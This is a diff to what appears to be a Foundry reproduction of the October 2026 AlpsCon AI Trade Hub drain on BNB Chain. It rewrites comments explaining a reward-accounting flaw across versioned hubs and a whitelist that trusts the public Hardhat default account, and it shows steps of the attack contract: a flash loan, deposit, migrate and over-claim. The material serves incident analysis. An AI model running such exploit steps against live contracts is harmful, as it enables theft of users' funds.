@@ -17,18 +17,18 @@ import {IERC20} from "forge-std/interfaces/IERC20.sol";
 // Decompiled exploit contract : https://decompiler.exvul.com/bsc/0xbe5d79b429308f6be75898dd31c5f3c0bd4ed13d
 //
 // @Summary
-// AlpsCon AI Trade Hub on BNB Chain gates its reward functions behind an onlyVerified whitelist
-// that still trusted 0xf39Fd6e51aad88F6F4ce6aB8827279cffFb92266, the canonical Hardhat/Anvil
-// default account #0 whose private key (0xac0974...f2ff80) is public knowledge. The attacker used
-// an EIP-7702 authorization, signed with that public key, to delegate the account to their own
-// exploit code, so any reward call made from it passed the whitelist check. On top of that, the
-// reward hubs are versioned (V6..V9) and each newer version imports the balances held in the
-// preceding one via migrate(); claimServiceResults() then multiplies those freshly imported
-// balances by the version's already-accumulated profitPerShare while the account's own
-// entryProfitPerShare is still zero, so a brand-new deposit is paid the full historical reward
-// history. The attacker flash-borrowed 1,027,990 USDC from Aave V3, bought ALPS, deposited into
-// the still-open V6 hub, imported that stake forward and over-claimed the accumulated rewards,
-// then unwound everything and repaid the loan. On-chain the attacker netted 152,295.3625 USDC.
+// AlpsCon AI Trade Hub on BNB Chain has several versions (V6..V9). V9 also counts the credits that a             
+// user still has in the older versions. It pays credits * (profitPerShare - entryProfitPerShare). If             
+// new credits appear in V6, V9 doesn't notice this. At the next claim the user's entryProfitPerShare             
+// is still zero, so V9 pays all the profits since its start for credits that are only a moment old.             
+// This is the bug, and every whitelisted user could use it. The attacker passed the whitelist             
+// because it contained 0xf39Fd6e51aad88F6F4ce6aB8827279cffFb92266, the first default account of             
+// Hardhat/Anvil. Its private key (0xac0974...f2ff80) is public. With an EIP-7702 authorization, signed             
+// with this key, the account ran the attacker's code. The attacker flash-borrowed 1,027,990 USDC from             
+// Aave V3, bought ALPS, deposited them into V6, claimed the profits of V9, withdrew the ALPS, sold             
+// them and repaid the loan. On-chain the attacker netted 152,295.3625 USDC.             
+//            
+//            
 //
 // @Reconstruction note
 // The real transaction's single claimServiceResults() on the V9 hub cascades internally and also
@@ -99,7 +99,7 @@ contract AlpsConExploit {
         ALPS.approve(address(HUB_V6), alpsIn);
         HUB_V6.purchaseServiceCredits(alpsIn);
 
-        // 3. import the fresh stake forward, then over-claim the accumulated V7/V8/V9 rewards
+        // 3. activate the new credits in V6, then claim the past profits of V9 for them      
         HUB_V6.migrate();
         HUB_V9.claimServiceResults();
 
@@ -148,8 +148,8 @@ contract AlpsConExploitTest is Test {
         exploit = new AlpsConExploit();
     }
 
-    // Confirms root cause (A): the reward hub still trusts the public Hardhat account on its
-    // whitelist at the fork block, and a fresh, non-whitelisted account is rejected.
+    // Shows how the attacker got in (A): the public Hardhat account is on the whitelist           
+    // of the hub at the fork block, and a fresh account is rejected.          
     function testWhitelistStillTrustsHardhatAccount() public {
         (, bytes memory verified) =
             WHITELIST.staticcall(abi.encodeWithSignature("isInWhiteList(address)", HARDHAT_ACCOUNT));
@@ -185,7 +185,7 @@ contract AlpsConExploitTest is Test {
  * testExploit() reproduces the AlpsCon AI Trade Hub drain of 18 Oct 2026 on BNB Chain, forked at
  * block 128315187 (one block before attack tx 0x824b83...5fc2).
  *
- * Two independent defects combine:
+ * (B) is the bug, (A) is the door:
  *
  *   (A) Access control. The reward hubs gate purchaseServiceCredits / migrate / claimServiceResults
  *       behind an onlyVerified whitelist (registry 0x9be3...9851). That whitelist still contained
